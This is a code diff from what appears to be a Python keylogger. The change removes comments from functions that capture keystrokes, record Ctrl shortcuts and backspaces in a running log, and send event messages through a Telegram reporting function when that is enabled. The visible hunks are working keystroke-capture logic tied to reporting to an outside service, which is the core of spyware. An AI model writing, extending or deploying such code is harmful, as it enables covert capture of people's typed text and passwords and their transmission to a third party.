@@ -57,26 +57,26 @@ SHORTCUT_LABELS = {
 
 
 CONTROL_CHAR_MAP = {
-    "\x03": "c", # Ctrl + C
-    "\x16": "v", # Ctrl + V
-    "\x18": "x", # Ctrl + X
-    "\x01": "a", # Ctrl + A
-    "\x13": "s", # Ctrl + S
-    "\x12": "r", # Ctrl + R
-    "\x14": "t", # Ctrl + T
-    "\x17": "w", # Ctrl + W
-    "\x15": "u", # Ctrl + U
-    "\x1a": "z", # Ctrl + Z
-    "\x19": "y", # Ctrl + Y
-    "\x10": "p", # Ctrl + P
-    "\x06": "f", # Ctrl + F
-    "\x0e": "n", # Ctrl + N
-    "\x04": "d", # Ctrl + D
-    "\x0c": "l", # Ctrl + L
-    "\x09": "i", # Ctrl + Shift + I
-    "\x1b": "e", # Win + .
-    "\x0d": "m", # Win + M
-    "\x0f": "o"  # Ctrl + O
+    "\x03": "c", 
+    "\x16": "v", 
+    "\x18": "x", 
+    "\x01": "a", 
+    "\x13": "s", 
+    "\x12": "r", 
+    "\x14": "t", 
+    "\x17": "w",  
+    "\x15": "u", 
+    "\x1a": "z", 
+    "\x19": "y", 
+    "\x10": "p", 
+    "\x06": "f", 
+    "\x0e": "n", 
+    "\x04": "d", 
+    "\x0c": "l", 
+    "\x09": "i", 
+    "\x1b": "e", 
+    "\x0d": "m", 
+    "\x0f": "o"  
 }
 
 def telegram_enabled():
@@ -152,7 +152,6 @@ def normalize_key_char(key):
         return char.lower()
     
     if hasattr(key, "vk") and isinstance(key.vk, int):
-        # Map letter and digit virtual-key codes directly
         if 65 <= key.vk <= 90:
             return chr(key.vk).lower()
         if 48 <= key.vk <= 57:
@@ -266,7 +265,6 @@ def get_shortcut_message(key):
 
 def log_key(key):
     global log_text
-    # Printable characters
     if hasattr(key, "char") and key.char is not None:
         normalized = normalize_key_char(key)
         if ctrl_pressed and normalized in SHORTCUT_LABELS:
@@ -275,7 +273,6 @@ def log_key(key):
             log_text += key.char
         return
 
-    # Enter
     if key == keyboard.Key.enter:
         log_text += "\n"
         info = "[ENTER pressed]"
@@ -284,14 +281,11 @@ def log_key(key):
             send_telegram_message(info)
         return
 
-    # Space
     if key == keyboard.Key.space:
         log_text += " "
         return
 
-    # Backspace
     if key == keyboard.Key.backspace:
-        # reflect deletion in the stored log
         log_text = log_text[:-1]
         info = "[BACKSPACE pressed]"
         print(info)
@@ -299,7 +293,6 @@ def log_key(key):
             send_telegram_message(info)
         return
 
-    # Ignore modifier keys from the log output
     if key in (
         keyboard.Key.alt, keyboard.Key.alt_l, keyboard.Key.alt_r,
         keyboard.Key.ctrl, keyboard.Key.ctrl_l, keyboard.Key.ctrl_r,
